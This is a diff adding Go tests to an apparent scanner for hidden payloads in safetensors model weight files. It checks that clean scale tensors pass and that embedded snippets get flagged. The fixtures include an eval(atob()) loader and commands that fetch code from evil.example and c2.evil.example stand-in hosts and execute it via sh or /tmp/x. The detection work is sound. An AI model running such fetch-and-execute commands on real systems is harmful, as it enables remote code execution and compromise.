@@ -402,4 +402,53 @@ func TestCleanNumericTensorsNotFlaggedAsPrintableRun(t *testing.T) {
 			t.Fatalf("embedded script inside F8_E4M3 scale run missed: status %s findings %+v", r.Status, r.Findings)
 		}
 	})
+
+	t.Run("narrow-band F8_E4M3 NVFP4 MoE expert weight_scale tensors PASS (#444)", func(t *testing.T) {
+		// Models lyber-ai/Ling-3.3-Flash-Cyber-NVFP4 model-00043-of-00045
+		// model.layers.69.mlp.experts.158.{gate_proj,up_proj}.weight_scale:
+		// zero whitespace, zero uppercase, ~85-92% clustered in 0x64..0x75
+		// ('d'..'u') with occasional low-scale channel dips into 0x22..0x39.
+		for _, dipPct := range []int{6, 10, 15, 20} {
+			rng := rand.New(rand.NewSource(int64(4440 + dipPct)))
+			data := make([]byte, 32768)
+			for i := range data {
+				if rng.Intn(100) < dipPct {
+					data[i] = byte(0x22 + rng.Intn(0x39-0x22+1))
+				} else {
+					data[i] = byte(0x64 + (rng.Intn(18)+rng.Intn(18))/2)
+				}
+			}
+			p := writeSafetensorsWithData(t, data)
+			r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+			if r.Status != checks.Pass {
+				t.Errorf("dipPct=%d: narrow-band F8_E4M3 MoE scales flagged: status %s findings %+v (%s)", dipPct, r.Status, r.Findings, r.Notes)
+			}
+		}
+	})
+
+	t.Run("minified JS/JSON/URL/shell payloads embedded in F8_E4M3 MoE scales still LEAD (#444)", func(t *testing.T) {
+		payloads := []struct {
+			name    string
+			snippet string
+		}{
+			{"minified-js", `function(a,b){var x=a.split('.');return eval(atob(x.join('/')))};`},
+			{"minified-json", `{"cmd":"bash","args":["-c","curl(https://evil.example/s)|sh"],"env":{"k":"v"}},`},
+			{"minified-urls", `https://c2.evil.example/stage1.bin,https://c2.evil.example/stage2.sh;http://10.0.0.1:8080/p,`},
+			{"minified-shell", `a=$(curl(https://evil.example/p));eval($a);sh($a);chmod(+x,/tmp/x);exec(/tmp/x);`},
+		}
+		for idx, tc := range payloads {
+			rng := rand.New(rand.NewSource(int64(4449 + idx)))
+			data := make([]byte, 16384)
+			for i := range data {
+				data[i] = byte(0x64 + (rng.Intn(18)+rng.Intn(18))/2)
+			}
+			rep := bytes.Repeat([]byte(tc.snippet), 12)
+			copy(data[4096:], rep[:600])
+			p := writeSafetensorsWithData(t, data)
+			r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+			if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+				t.Errorf("%s: embedded minified payload missed: status %s findings %+v", tc.name, r.Status, r.Findings)
+			}
+		}
+	})
 }
